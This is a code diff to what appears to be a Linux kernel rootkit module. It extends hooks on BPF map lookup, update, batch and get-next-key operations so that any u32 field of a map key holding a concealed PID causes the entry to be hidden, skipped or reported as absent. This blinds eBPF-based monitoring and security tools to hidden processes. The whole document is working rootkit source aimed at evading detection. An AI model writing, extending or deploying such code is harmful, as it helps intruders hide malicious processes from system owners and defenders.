@@ -464,19 +464,61 @@ static notrace void find_config_map_va(void)
     }
 }
 
+#define NCH_BPF_KEY_SCAN_MAX 4096
+
+/* Composite map keys can carry the hidden PID in any u32 field, not only
+ * the first one. Scan the bounded key from kernel memory (helper path) or
+ * user memory (raw bpf() path). */
+static notrace bool nch_bpf_kkey_hidden(const void *key, u32 key_size)
+{
+    const u32 *p = (const u32 *)key;
+    u32 words, i;
+
+    if (!key || key_size < sizeof(u32))
+        return false;
+    words = key_size / sizeof(u32);
+    if (words > NCH_BPF_KEY_SCAN_MAX / sizeof(u32))
+        words = NCH_BPF_KEY_SCAN_MAX / sizeof(u32);
+    for (i = 0; i < words; i++) {
+        u32 v = READ_ONCE(p[i]);
+
+        if (v > 0 && v < PID_MAX_VALUE &&
+            should_hide_any_pid_by_int((int)v))
+            return true;
+    }
+    return false;
+}
+
+static notrace bool nch_bpf_ukey_hidden(u64 key_ptr, u32 key_size)
+{
+    u32 words, i, kv;
+
+    if (!key_ptr || key_size < sizeof(u32))
+        return false;
+    words = key_size / sizeof(u32);
+    if (words > NCH_BPF_KEY_SCAN_MAX / sizeof(u32))
+        words = NCH_BPF_KEY_SCAN_MAX / sizeof(u32);
+    for (i = 0; i < words; i++) {
+        if (get_user(kv, (u32 __user *)(unsigned long)
+                           (key_ptr + (u64)i * sizeof(u32))))
+            return false;
+        if (kv > 0 && kv < PID_MAX_VALUE &&
+            should_hide_any_pid_by_int((int)kv))
+            return true;
+    }
+    return false;
+}
+
 static void *(*orig_bpf_map_lookup_elem)(struct bpf_map *map, const void *key) = NULL;
 
 static notrace void *hook_bpf_map_lookup_elem(struct bpf_map *map, const void *key)
 {
-    void *ret; u32 v;
+    void *ret;
     if (!orig_bpf_map_lookup_elem) return NULL;
     if (is_obf_config_map(map)) return orig_bpf_map_lookup_elem(map, key);
     ret = orig_bpf_map_lookup_elem(map, key);
-    if (ret && map && key && map->key_size >= sizeof(u32)) {
-        v = *(const u32 *)key;
-        if (v > 0 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v))
-            return NULL;
-    }
+    if (ret && map && key && nch_bpf_kkey_hidden(key, map->key_size))
+        return NULL;
     return ret;
 }
 
@@ -486,14 +528,10 @@ static long (*orig_bpf_map_update_elem)(struct bpf_map *map, void *key,
 static notrace long hook_bpf_map_update_elem(struct bpf_map *map, void *key,
                                               void *value, u64 flags)
 {
-    u32 v;
     if (!orig_bpf_map_update_elem) return -ENOSYS;
     if (is_obf_config_map(map)) return orig_bpf_map_update_elem(map, key, value, flags);
-    if (map && key && map->key_size >= sizeof(u32)) {
-        v = *(const u32 *)key;
-        if (v > 0 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v))
-            return 0;
-    }
+    if (map && key && nch_bpf_kkey_hidden(key, map->key_size))
+        return 0;
     return orig_bpf_map_update_elem(map, key, value, flags);
 }
 
@@ -1024,19 +1062,6 @@ static asmlinkage long (*orig_bpf_ia32)(const struct pt_regs *);
  * from an arbitrary file descriptor passed to bpf(). */
 static const struct file_operations *bpf_map_fops_p;
 
-static notrace bool nch_bpf_key_hidden(u64 key_ptr)
-{
-    u32 kv;
-
-    if (!key_ptr)
-        return false;
-    if (get_user(kv, (u32 __user *)(unsigned long)key_ptr))
-        return false;
-    return kv > 0 && kv < PID_MAX_VALUE &&
-           should_hide_any_pid_by_int((int)kv);
-}
-
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
 static notrace bool nch_bpf_map_from_fd(u32 map_fd, struct bpf_map **map_out,
                                         struct fd *fd_out)
 {
@@ -1055,6 +1080,22 @@ static notrace bool nch_bpf_map_from_fd(u32 map_fd, struct bpf_map **map_out,
     }
     return true;
 }
+
+static notrace u32 nch_bpf_map_key_size(u32 map_fd)
+{
+    struct bpf_map *map = NULL;
+    struct fd mf;
+    u32 ks = 0;
+
+    if (nch_bpf_map_from_fd(map_fd, &map, &mf)) {
+        if (map && map->key_size >= sizeof(u32))
+            ks = map->key_size;
+        fdput(mf);
+    }
+    return ks;
+}
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
 
 /* Copy one batch entry leftwards in user memory without a large allocation.
  * Use get_user/put_user byte transfers: they do not run hardened-usercopy
@@ -1100,7 +1141,7 @@ static notrace int nch_bpf_batch_compact(u64 keys, u64 values, u32 count,
     for (i = 0; i < count; i++) {
         u64 kp = keys + (u64)i * key_size;
 
-        if (key_size >= sizeof(u32) && nch_bpf_key_hidden(kp))
+        if (key_size >= sizeof(u32) && nch_bpf_ukey_hidden(kp, key_size))
             continue;
         if (w != i) {
             if (nch_user_move(keys + (u64)w * key_size, kp, key_size))
@@ -1213,19 +1254,33 @@ static notrace long bpf_syscall_dispatch(const struct pt_regs *regs,
          cmd == BPF_MAP_DELETE_ELEM ||
          cmd == BPF_MAP_LOOKUP_AND_DELETE_ELEM) && uattr) {
         u64 key_ptr = 0;
+        u32 map_fd = 0, ks = sizeof(u32);
         bool lookup = (cmd == BPF_MAP_LOOKUP_ELEM ||
                        cmd == BPF_MAP_LOOKUP_AND_DELETE_ELEM);
 
+        if (!get_user(map_fd, &uattr->map_fd)) {
+            u32 mks = nch_bpf_map_key_size(map_fd);
+
+            if (mks)
+                ks = mks;
+        }
         if (!get_user(key_ptr, &uattr->key) &&
-            nch_bpf_key_hidden(key_ptr))
+            nch_bpf_ukey_hidden(key_ptr, ks))
             return lookup ? -ENOENT : 0;
     }
 
     if (cmd == BPF_MAP_GET_NEXT_KEY && uattr) {
         u64 orig_key = 0, next_key = 0;
+        u32 map_fd = 0, ks = sizeof(u32);
         int iter;
         bool skipped_hidden = false;
 
+        if (!get_user(map_fd, &uattr->map_fd)) {
+            u32 mks = nch_bpf_map_key_size(map_fd);
+
+            if (mks)
+                ks = mks;
+        }
         if (get_user(orig_key, &uattr->key))
             return orig_fn(regs);
         for (iter = 0; iter < 4096; iter++) {
@@ -1234,7 +1289,7 @@ static notrace long bpf_syscall_dispatch(const struct pt_regs *regs,
                 break;
             if (get_user(next_key, &uattr->next_key) || !next_key)
                 break;
-            if (!nch_bpf_key_hidden(next_key))
+            if (!nch_bpf_ukey_hidden(next_key, ks))
                 break;
             skipped_hidden = true;
             /* Hidden next key: continue the walk from it, but point the
